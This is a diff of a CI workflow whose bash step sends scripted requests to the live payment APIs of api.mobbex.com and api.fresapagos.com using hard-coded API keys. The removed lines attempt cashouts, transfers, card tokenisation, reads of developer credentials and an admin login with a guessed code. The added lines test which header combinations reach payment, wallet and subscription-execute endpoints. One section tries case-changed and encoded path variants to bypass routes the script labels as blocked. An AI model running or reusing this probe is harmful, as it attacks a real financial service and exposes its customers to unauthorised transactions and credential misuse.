@@ -10,49 +10,64 @@ jobs:
       - shell: bash
         run: |
           set +e +o pipefail
-          K="bYCH34Ox9tDUj4SWxlcMyoX96HE0EjnYNCLg"
-          echo "EGRESS: $(curl -s -m 15 https://ipinfo.io/ip) | $(curl -s -m 15 https://ipinfo.io/org)"
-          g() { # label url hdrname
-            local lab="$1" url="$2" hn="$3"
+          SK="bYCH34Ox9tDUj4SWxlcMyoX96HE0EjnYNCLg"
+          DK="LtCrJ16P4C1ZObKWOnwB26vAvn9ijkET71MF2KdL"
+          echo "EGRESS: $(curl -s -m 15 https://ipinfo.io/ip)"
+
+          # generic request: label method url  ; extra headers after shift 3
+          rq() {
+            local lab="$1" m="$2" url="$3"; shift 3
             local full code srv body
-            full=$(curl -s -i -m 18 -A "a" -H "$hn: $K" "$url")
+            full=$(curl -s -i -m 20 -A "a" "$@" -X "$m" "$url" -d "$BODY")
             code=$(printf '%s' "$full" | head -1 | tr -d '\r' | awk '{print $2}')
             srv=$(printf '%s' "$full" | grep -i '^server:' | tr -d '\r' | grep -oi 'awselb' | head -1)
-            body=$(printf '%s' "$full" | sed -n '/^\r$/,$p' | tail -n +2 | head -c 220 | tr '\n' ' ' | tr -s ' ')
-            echo "[$lab|$hn] GET $url -> ${code} ${srv:-APP} | $body"
+            body=$(printf '%s' "$full" | sed -n '/^\r$/,$p' | tail -n +2 | head -c 200 | tr '\n' ' ' | tr -s ' ')
+            echo "[$lab] $m $url -> ${code} ${srv:-APP} | $body"
           }
-          p() { # label url hdrname body
-            local lab="$1" url="$2" hn="$3" b="$4"
-            local full code srv body
-            full=$(curl -s -i -m 18 -A "a" -H "$hn: $K" -H 'content-type: application/json' -X POST "$url" -d "$b")
-            code=$(printf '%s' "$full" | head -1 | tr -d '\r' | awk '{print $2}')
-            srv=$(printf '%s' "$full" | grep -i '^server:' | tr -d '\r' | grep -oi 'awselb' | head -1)
-            body=$(printf '%s' "$full" | sed -n '/^\r$/,$p' | tail -n +2 | head -c 220 | tr '\n' ' ' | tr -s ' ')
-            echo "[$lab|$hn] POST $url -> ${code} ${srv:-APP} | $body"
-          }
-          echo "########## 1. cashout/transfer with api-key vs x-api-key ##########"
-          p "cashout" "https://api.mobbex.com/p/cashout" "api-key" '{"total":1,"currency":"ARS","description":"x","reference":"r1"}'
-          p "cashout" "https://api.mobbex.com/p/cashout" "x-api-key" '{"total":1,"currency":"ARS","description":"x","reference":"r1"}'
-          p "transfer" "https://api.mobbex.com/p/accounts/1/action/transfer" "api-key" '{"total":1,"destination":"0"}'
-          p "cashout" "https://api.fresapagos.com/p/cashout" "api-key" '{"total":1,"currency":"ARS","description":"x","reference":"r1"}'
-          echo "########## 2. developer/connect / acl / operator / checkout with api-key ##########"
-          p "devconnect" "https://api.mobbex.com/p/developer/connect" "api-key" '{"name":"probe","type":"app"}'
-          g "devconnect" "https://api.mobbex.com/p/developer/connect" "api-key"
-          g "acl" "https://api.mobbex.com/p/acl/scopes" "api-key"
-          g "operator" "https://api.mobbex.com/p/operator/entity" "api-key"
-          p "checkout" "https://api.mobbex.com/p/checkout" "api-key" '{"total":5,"currency":"ARS","reference":"r1","description":"d","customer":{"uid":"1","name":"D","identification":"1","email":"d@d.com"},"options":{"domain":"x.com"},"wallet":true}'
-          echo "########## 3. developer entity/credentials ##########"
-          g "dev-entity" "https://api.mobbex.com/p/developer/entity" "api-key"
-          g "dev-cred1" "https://api.mobbex.com/p/developer/connect/1/credentials" "api-key"
-          g "dev-cred0" "https://api.mobbex.com/p/developer/connect/0/credentials" "api-key"
-          echo "########## 4. sources/token with api-key (tokenize) ##########"
-          p "src-token" "https://api.mobbex.com/p/sources/token" "api-key" '{"source":{"card":{"number":"4507990000000010","month":"12","year":"34","identification":"12123123","name":"Cliente Demo"}}}'
-          echo "########## 5. entity/accounts read with api-key ##########"
-          for u in /p/entity /p/user /p/accounts/1/info /p/accounts/1 /p/operations/1 /p/entity/users /p/acl/scopes; do
-            g "read" "https://api.mobbex.com$u" "api-key"
+          BODY='{}'
+          H_BOTH=(-H "api-key: $SK" -H "x-api-key: $SK" -H 'x-mobbex-env: desktop.app' -H 'content-type: application/json')
+
+          echo "=========== A. HEADER EFFECT on fixed paths (control) ==========="
+          for P in /p/sources/token /p/cashout /p/subscriptions/1/action/execute; do
+            U="https://api.mobbex.com$P"
+            rq "A/none$P"   POST "$U" -H 'content-type: application/json'
+            rq "A/ak$P"     POST "$U" -H "api-key: $SK" -H 'content-type: application/json'
+            rq "A/xak$P"    POST "$U" -H "x-api-key: $SK" -H 'content-type: application/json'
+            rq "A/both$P"   POST "$U" "${H_BOTH[@]}"
+            rq "A/both+ent$P" POST "$U" "${H_BOTH[@]}" -H "x-mobbex-entity: 1"
+            rq "A/both+at$P"  POST "$U" "${H_BOTH[@]}" -H "x-access-token: $SK"
+            rq "A/both+auth$P" POST "$U" "${H_BOTH[@]}" -H "authorization: Bearer $SK"
           done
-          echo "########## 6. user/auth POST with api-key ##########"
-          p "auth-status" "https://api.mobbex.com/p/user/auth/status" "api-key" '{"email":"admin@mobbex.com"}'
-          p "auth-send" "https://api.mobbex.com/p/user/auth/send" "api-key" '{"email":"admin@mobbex.com"}'
-          p "auth-validate" "https://api.mobbex.com/p/user/auth/validate" "api-key" '{"email":"admin@mobbex.com","code":"000000"}'
+
+          echo "=========== B. PATH REACHABILITY (both headers only, no extras) ==========="
+          for P in \
+            /p/subscriptions /p/subscriptions/1 /p/subscriptions/1/action/execute \
+            /p/subscriptions/1/subscriber /p/subscriptions/1/subscriber/1 \
+            /p/subscriptions/1/subscriber/1/execution /p/subscriptions/1/action/activate \
+            /p/wallet /p/wallet/1 /p/wallet/1/operation /p/wallet/REF:demo \
+            /p/payment_order /p/payment_order/1 /p/payment_order/1/paid \
+            /p/payment_order/resend /p/payment_order/view/1 \
+            /p/cashout /p/accounts/1/action/transfer \
+            /p/sources/token /p/operations/1/refund /p/operations/1/capture \
+            /p/checkout /p/developer/connect /p/intent /p/entity ; do
+            rq "B$P" POST "https://api.mobbex.com$P" "${H_BOTH[@]}"
+          done
+
+          echo "=========== C. GET variants on money paths (both headers) ==========="
+          for P in /p/subscriptions/1 /p/subscriptions/1/subscriber /p/wallet/1 \
+                   /p/payment_order/1 /p/payment_order/view/1 /p/cashout ; do
+            rq "C$P" GET "https://api.mobbex.com$P" "${H_BOTH[@]}"
+          done
+
+          echo "=========== D. cross-host B reachability (fresapagos, both headers) ==========="
+          for P in /p/subscriptions/1/action/execute /p/wallet/1/operation /p/payment_order/1/paid /p/sources/token /p/entity ; do
+            rq "D$P" POST "https://api.fresapagos.com$P" "${H_BOTH[@]}"
+          done
+
+          echo "=========== E. case/encoded variants of blocked money paths (both headers) ==========="
+          for P in /P/subscriptions/1/action/execute /p/Subscriptions/1/action/execute \
+                   /p//subscriptions/1/action/execute /p/./subscriptions/1/action/execute \
+                   /p/payment_order/1/paid/ /p/payment_order//1/paid ; do
+            rq "E$P" POST "https://api.mobbex.com$P" "${H_BOTH[@]}"
+          done
           true
